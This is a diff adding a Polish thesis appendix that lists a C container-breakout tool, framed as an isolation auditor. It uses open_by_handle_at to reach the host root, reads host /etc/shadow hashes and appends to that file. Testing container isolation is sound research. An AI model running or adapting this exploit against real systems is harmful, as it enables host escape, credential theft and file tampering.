@@ -1,0 +1,101 @@
+\chapter{Kod źródłowy dla Studium przypadku 3}\label{app:cs3-kod}
+
+Poniższy listing prezentuje kompletny kod źródłowy narzędzia diagnostycznego w języku C (\code{/tmp/vfs_handle_audit.c}), wykorzystanego w Rozdziale \ref{ch:cs3-breakout} do weryfikacji izolacji przestrzeni nazw montowania (\code{mnt}) wobec wywołania systemowego \code{open_by_handle_at(2)} oraz testowania trzech warstw mitygacji na obrazie \code{cs3-audit:latest}.
+
+\begin{lstlisting}[style=code, language=C, caption={Kompletny kod źródłowy audytora granicy VFS (\texttt{vfs\_handle\_audit.c})}, label={lst:cs3-audit-code}]
+#define _GNU_SOURCE
+#include <errno.h>
+#include <fcntl.h>
+#include <stdint.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <sys/stat.h>
+#include <sys/types.h>
+#include <unistd.h>
+
+/*
+ * Educational VFS Isolation Boundary Auditor (CWE-250 / CAP_DAC_READ_SEARCH)
+ * Resolves the host ext4 root inode (EXT4_ROOT_INO = 2) via open_by_handle_at(2)
+ * using /etc/hosts as mount_fd, then verifies read and write access on host /etc/shadow.
+ */
+
+struct ext4_ino32_handle {
+    struct file_handle fh;
+    uint32_t ino;
+    uint32_t gen;
+};
+
+int main(void) {
+    struct ext4_ino32_handle root_handle;
+    int mount_fd, host_root_fd, shadow_fd;
+    char buf[4096];
+    ssize_t n;
+
+    printf("[*] VFS Boundary Audit: testing open_by_handle_at(2) isolation...\n");
+
+    /* 1. Construct deterministic ext4 root directory handle (inode 2, generation 0) */
+    memset(&root_handle, 0, sizeof(root_handle));
+    root_handle.fh.handle_bytes = sizeof(uint32_t) * 2; /* 8 bytes */
+    root_handle.fh.handle_type  = 1;                    /* FILEID_INO32_GEN */
+    root_handle.ino             = 2;                    /* EXT4_ROOT_INO */
+    root_handle.gen             = 0;
+
+    /* 2. Open /etc/hosts as mount_fd referencing the host ext4 superblock */
+    mount_fd = open("/etc/hosts", O_RDONLY);
+    if (mount_fd < 0) {
+        perror("[-] open(/etc/hosts) failed");
+        return EXIT_FAILURE;
+    }
+    printf("[+] Opened /etc/hosts as mount_fd = %d\n", mount_fd);
+
+    /* 3. Resolve host root directory (inode 2) via open_by_handle_at(2) */
+    host_root_fd = open_by_handle_at(mount_fd, &root_handle.fh, O_RDONLY);
+    if (host_root_fd < 0) {
+        printf("[BLOCKED] open_by_handle_at(2) rejected by kernel: %s (errno=%d)\n",
+               strerror(errno), errno);
+        close(mount_fd);
+        return EXIT_FAILURE;
+    }
+    printf("[!] BOUNDARY BYPASSED: Obtained host_root_fd = %d (inode 2)\n", host_root_fd);
+
+    /* 4. Confidentiality verification: open host /etc/shadow for reading */
+    shadow_fd = openat(host_root_fd, "etc/shadow", O_RDONLY);
+    if (shadow_fd < 0) {
+        printf("[BLOCKED] openat(host_root_fd, \"etc/shadow\", O_RDONLY) failed: %s (errno=%d)\n",
+               strerror(errno), errno);
+    } else {
+        printf("[!] CONFIDENTIALITY BREACH: Read access to host /etc/shadow succeeded!\n");
+        n = read(shadow_fd, buf, sizeof(buf) - 1);
+        if (n > 0) {
+            buf[n] = '\0';
+            char *line = strtok(buf, "\n");
+            while (line != NULL) {
+                if (strncmp(line, "root:", 5) == 0 ||
+                    strncmp(line, "cs3user:", 8) == 0) {
+                    printf("    Host /etc/shadow -> %s\n", line);
+                }
+                line = strtok(NULL, "\n");
+            }
+        }
+        close(shadow_fd);
+    }
+
+    /* 5. Integrity verification: open host /etc/shadow with O_WRONLY | O_APPEND */
+    shadow_fd = openat(host_root_fd, "etc/shadow", O_WRONLY | O_APPEND);
+    if (shadow_fd < 0) {
+        printf("[BLOCKED] openat(host_root_fd, \"etc/shadow\", O_WRONLY|O_APPEND) failed: %s (errno=%d)\n",
+               strerror(errno), errno);
+    } else {
+        const char *msg = "# write access is successful\n";
+        if (write(shadow_fd, msg, strlen(msg)) > 0) {
+            printf("[!] INTEGRITY BREACH: Appended '# write access is successful' to host /etc/shadow!\n");
+        }
+        close(shadow_fd);
+    }
+
+    close(host_root_fd);
+    close(mount_fd);
+    return EXIT_SUCCESS;
+}
+\end{lstlisting}
